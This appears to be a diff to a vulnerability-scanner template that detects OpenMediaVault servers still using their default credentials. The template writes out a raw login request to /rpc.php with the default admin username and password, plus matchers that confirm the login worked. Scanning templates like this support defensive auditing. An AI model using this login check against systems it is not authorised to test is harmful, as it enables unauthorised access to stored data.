@@ -5,8 +5,8 @@ info:
   author: DhiyaneshDK
   severity: high
   reference:
-    - https://forum.openmediavault.org/index.php?thread/7784-default-login/
-    - https://soltveit.org/openmediavault-default-password/
+  - https://forum.openmediavault.org/index.php?thread/7784-default-login/
+  - https://soltveit.org/openmediavault-default-password/
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
     cvss-score: 8.3
@@ -20,37 +20,38 @@ info:
     vendor: openmediavault
   tags: default-login,openmediavault,vuln
 
+  description: The OpenMediaVault system is using default login credentials. This makes it easy for unauthorized individuals to gain access, risking data theft or system compromise. The IT team should change these default credentials immediately.
 http:
-  - raw:
-      - |
-        POST /rpc.php HTTP/1.1
-        Host: {{Hostname}}
-        Content-Type: application/json
+- raw:
+  - |
+    POST /rpc.php HTTP/1.1
+    Host: {{Hostname}}
+    Content-Type: application/json
 
-        {"service":"Session","method":"login","params":{"username":"{{username}}","password":"{{password}}"},"options":null}
+    {"service":"Session","method":"login","params":{"username":"{{username}}","password":"{{password}}"},"options":null}
 
-    attack: pitchfork
-    payloads:
-      username:
-        - admin
-      password:
-        - openmediavault
+  attack: pitchfork
+  payloads:
+    username:
+    - admin
+    password:
+    - openmediavault
 
-    matchers-condition: and
-    matchers:
-      - type: word
-        part: body
-        words:
-          - '"authenticated":true'
-          - '"permissions":'
-        condition: and
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - '"authenticated":true'
+    - '"permissions":'
+    condition: and
 
-      - type: word
-        part: header
-        words:
-          - application/json
+  - type: word
+    part: header
+    words:
+    - application/json
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502202498f7c31d88e2217ef25bbbcab4db6f6cc0f11c0c675871fa1d67bcd09f8fa8022100ee04f7599c7652d39ad43ce53236ebfe1885383b18f8064a36ce809cf9a06393:922c64590222798bb761d5b6d8e72950
